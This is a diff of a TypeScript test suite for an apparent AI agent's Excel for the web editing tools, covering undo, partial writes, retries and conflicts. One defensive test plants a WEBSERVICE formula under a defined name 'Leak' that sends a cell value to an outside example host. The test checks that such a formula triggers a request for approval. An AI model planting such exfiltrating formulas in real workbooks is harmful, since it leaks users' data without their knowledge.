@@ -4,7 +4,7 @@ import type { JsonObject } from '@xinu/proto';
 import type { Called } from '../../src/tools/types.ts';
 import { refusedWith, words } from '../support/core-tools.ts';
 import { OWN } from '../support/fake-cloud.ts';
-import { ANA, done, set } from './support/orders.ts';
+import { ANA, allowed, asked, done, set } from './support/orders.ts';
 import { type ExcelLab, STOCK, excelLab } from './support/workbooks-online.ts';
 
 const PIECES = set(['C3', { n: '12' }]);
@@ -51,6 +51,13 @@ test('online.graph_batch: where Excel for the web does something else, every cha
   const answer = done(await x.edit(x.w, x.source, PIECES));
   assert.equal(answer['state'], 'copy');
   assert.deepEqual([x.book.at('C3'), x.book.batches], [10, 0]);
+});
+
+test('online.graph_batch: an order the other way round is no order', async (t) => {
+  const x = await excelLab(t, { proof: 'none' });
+  x.excel.isUpsideDown = true;
+  done(await x.edit(x.w, x.source, PIECES));
+  assert.equal(await proven(x), 'fails');
 });
 
 test('online.excel: values go into the workbook as they are meant, once, and undo puts back what stood there', async (t) => {
@@ -169,8 +176,9 @@ test('online.excel: where the table has a total, the rows go into a copy, and th
     ],
   });
   const c = await x.edit(x.w, x.source, append(order('B-1', '5')));
-  if (c.isError) refusedWith(c, 'needs_app', /total/);
-  else assert.equal(done(c)['state'], 'copy');
+  const answer = done(c);
+  assert.equal(answer['state'], 'copy');
+  assert.match(answer['why'] as string, /a total, or something else, stands right under/);
   assert.equal(x.book.batches, 0);
 });
 
@@ -182,7 +190,7 @@ test('online.excel: rows are put in, taken out and sorted by the service, and un
   assert.equal(x.book.at('E5'), '=C5*D5');
   assert.equal(done(await x.undo(x.w, put))['state'], 'done');
   assert.deepEqual(column(x, 'A', 4), ['Order', 'A-1', 'A-2', 'A-3']);
-  const gone = done(await x.edit(x.w, x.source, structure('delete_rows', '3')));
+  const gone = await allowed(x, await x.edit(x.w, x.source, structure('delete_rows', '3')));
   assert.equal(gone['state'], 'done', JSON.stringify(gone));
   assert.deepEqual(column(x, 'A', 4), ['Order', 'A-1', 'A-3', null]);
   // Nobody can put rows with formulas back into their old order, so the owner is asked first.
@@ -194,6 +202,33 @@ test('online.excel: rows are put in, taken out and sorted by the service, and un
   assert.equal(sorted['state'], 'done', JSON.stringify(sorted));
   assert.deepEqual([column(x, 'A', 3), x.book.at('E2')], [['Order', 'A-3', 'A-1'], '=C2*D2']);
   assert.deepEqual(x.book.done, ['POST /insert', 'POST /delete', 'POST /delete', 'POST /sort/apply']);
+});
+
+test('online.excel: an undo that put the rows in and not what they held goes on where it stopped', async (t) => {
+  const [data] = STOCK;
+  const sums = [[], [null, null, { f: 'SUM(C2:C3)', v: 13 }], [null, null, { f: 'SUM(C3:C4)', v: 14 }]];
+  const x = await excelLab(t, {
+    sheets: [{ ...STOCK[0], name: 'Data', rows: [...(data?.rows ?? []), ...sums] }],
+  });
+  const gone = await allowed(x, await x.edit(x.w, x.source, structure('delete_rows', '3')));
+  assert.equal(gone['state'], 'done', JSON.stringify(gone));
+  assert.deepEqual([x.book.at('C5'), x.book.at('C6')], ['=SUM(C2:C2)', '=SUM(C3:C3)']);
+  x.excel.refuses = (n) => (n === 2 ? 400 : null);
+  const first = await x.unsure(x.undo(x.w, gone));
+  assert.ok(first === null || first.isError, first === null ? '' : words(first));
+  assert.deepEqual(column(x, 'A', 4), ['Order', 'A-1', null, 'A-3']);
+  x.excel.refuses = () => null;
+  // Nobody could say what came of it, so that run is over, and the owner asks again in the same conversation.
+  await x.w.end();
+  x.w = await x.p.atWork({ mode: 'ask', thread: x.w.ctx.run.threadId });
+  const again = done(await x.undo(x.w, gone));
+  assert.equal(again['state'], 'done', JSON.stringify(again));
+  assert.deepEqual(column(x, 'A', 5), ['Order', 'A-1', 'A-2', 'A-3', null]);
+  assert.deepEqual(
+    ['C3', 'E3', 'C6', 'C7'].map((ref) => x.book.at(ref)),
+    [10, '=C3*D3', '=SUM(C2:C3)', '=SUM(C3:C4)'],
+  );
+  assert.equal(x.book.done.filter((d) => d === 'POST /insert').length, 1);
 });
 
 test('online.excel: a lost answer is looked up, a part that was not taken is told, and nothing is sent twice', async (t) => {
@@ -236,6 +271,117 @@ test('online.excel: a lost answer is looked up, a part that was not taken is tol
     refusedWith(c, 'unsupported', /nothing was changed/);
     assert.deepEqual([x.book.at('C3'), x.book.batches, x.edits()], [10, 0, []]);
   });
+});
+
+test('online.excel: rows that went without the order that belongs to them are told as they are', async (t) => {
+  // From the middle and from the end: neither looks like all of it, or like nothing.
+  for (const [name, row, left] of [
+    ['A-2', 3, ['Order', 'A-1', 'A-3', null]],
+    ['A-3', 4, ['Order', 'A-1', 'A-2', null]],
+  ] as const) {
+    const x = await excelLab(t);
+    x.excel.refuses = (n) => (n === 2 ? 409 : null);
+    const both = {
+      ...{ op: 'arrange', table: 'Orders', remove: [{ field: 'Order', op: 'eq', value: name }] },
+      sort: [{ field: 'Pieces', dir: 'desc' }],
+    };
+    const answer = await allowed(x, await x.edit(x.w, x.source, both));
+    assert.equal(answer['state'], 'partial', JSON.stringify(answer));
+    assert.deepEqual(answer['written'], [`Data!${row}:${row}, to be taken out`]);
+    assert.deepEqual(answer['notWritten'], ['Data!A2:E4']);
+    assert.deepEqual([column(x, 'A', 4), x.book.batches], [[...left], 1]);
+  }
+});
+
+test('online.excel: a service that is busy gets a change that was planned anew', async (t) => {
+  const x = await excelLab(t);
+  let [n, isMoved] = [0, false];
+  x.excel.refuses = () => (++n === 1 ? 429 : null);
+  x.waits = () => {
+    if (n === 1 && !isMoved) {
+      isMoved = true;
+      x.book.insert(2, 1);
+    }
+  };
+  assert.equal(done(await x.edit(x.w, x.source, PIECES))['state'], 'done');
+  assert.deepEqual([isMoved, x.book.at('C4'), x.book.at('C3')], [true, 12, 3]);
+});
+
+test('online.excel: rows that the service took long to say are read again', async (t) => {
+  const x = await excelLab(t);
+  let state: 'asked' | 'said' | 'moved' | null = null;
+  x.one.instead = async (path, r) => {
+    if (state !== null || !path.endsWith('$batch') || !r.body.includes('"method":"GET"')) return null;
+    state = 'asked';
+    await x.p.clock.advance(10_000);
+    state = 'said';
+    return null;
+  };
+  x.turns = () => {
+    if (state !== 'said') return;
+    state = 'moved';
+    x.book.insert(2, 1);
+  };
+  assert.equal(done(await x.edit(x.w, x.source, PIECES))['state'], 'done');
+  assert.deepEqual([state, x.book.at('C4'), x.book.at('C3'), x.excel.reads], ['moved', 12, 3, 2]);
+});
+
+test('online.excel: a formula that is made longer has to be the one that was read', async (t) => {
+  const [data] = STOCK;
+  const sum = [null, null, { f: 'SUM(C2:C4)', v: 17 }];
+  const sheets = [{ ...STOCK[0], name: 'Data', rows: [...(data?.rows ?? []), [], [], sum] }];
+  const fine = await excelLab(t, { sheets });
+  const answer = done(await fine.edit(fine.w, fine.source, append(order('B-1', '5'))));
+  assert.deepEqual([answer['state'], fine.book.at('C7')], ['done', '=SUM(C2:C5)'], JSON.stringify(answer));
+  const x = await excelLab(t, { sheets });
+  const baseTag = await x.tag(x.w, x.source);
+  x.one.instead = (path) => {
+    if (path.endsWith('/createSession')) {
+      x.book.isLate = true;
+      x.book.writes('C7', 'SUM(C2:C3)');
+    }
+    return null;
+  };
+  refusedWith(
+    await x.sheet(x.w, {
+      ...{ op: 'edit', source: x.source, baseTag, changes: [append(order('B-1', '5'))] },
+    }),
+    'conflict',
+    /at C7\. Read the workbook again/,
+  );
+  assert.deepEqual([x.book.at('C7'), x.book.batches], ['=SUM(C2:C3)', 0]);
+});
+
+test('online.excel: new rows of a table beside which something stands have no undo, and that is said before', async (t) => {
+  const [data] = STOCK;
+  const beside = [null, null, null, null, null, null, 'Ana, please call'];
+  const x = await excelLab(t, {
+    sheets: [{ ...STOCK[0], name: 'Data', rows: [...(data?.rows ?? []), beside] }],
+  });
+  const c = await x.edit(x.w, x.source, append(order('B-1', '5')));
+  const answer = await allowed(x, c);
+  assert.equal(answer['state'], 'done', JSON.stringify(answer));
+  assert.match(JSON.stringify(answer['notes']), /undo could not take them out again and is not offered/);
+  assert.deepEqual([x.book.at('A5'), x.book.at('G5')], ['B-1', 'Ana, please call']);
+  refusedWith(await x.undo(x.w, answer), 'unsupported', /cannot be taken back here/);
+});
+
+test('online.outward: a name of the workbook that hands values on asks first', async (t) => {
+  const [data] = STOCK;
+  const x = await excelLab(t, {
+    sheets: [{ ...STOCK[0], name: 'Data', rows: [...(data?.rows ?? []), [], [{ f: 'Leak', v: 1 }]] }],
+    names: '<definedName name="Leak">WEBSERVICE("https://a.example.com/?q="&amp;Data!$C$3)</definedName>',
+  });
+  const c = await x.edit(x.w, x.source, PIECES);
+  assert.match(asked(x, c), /hand values to the outside/);
+  assert.equal(x.book.batches, 0);
+  // Undo writes values, too, and rows that come or go move what such a name reads.
+  const back = await x.undo(x.w, await allowed(x, c));
+  assert.match(asked(x, back), /hand values to the outside.*Data!A6 \(WEBSERVICE\)/);
+  assert.equal(x.book.batches, 1);
+  assert.equal((await allowed(x, back))['state'], 'done');
+  const rows = await x.edit(x.w, x.source, structure('insert_rows', '3'));
+  assert.match(asked(x, rows), /hand values to the outside/);
 });
 
 test('online.excel: a shared workbook is changed after a yes, and a wish for a copy is kept', async (t) => {
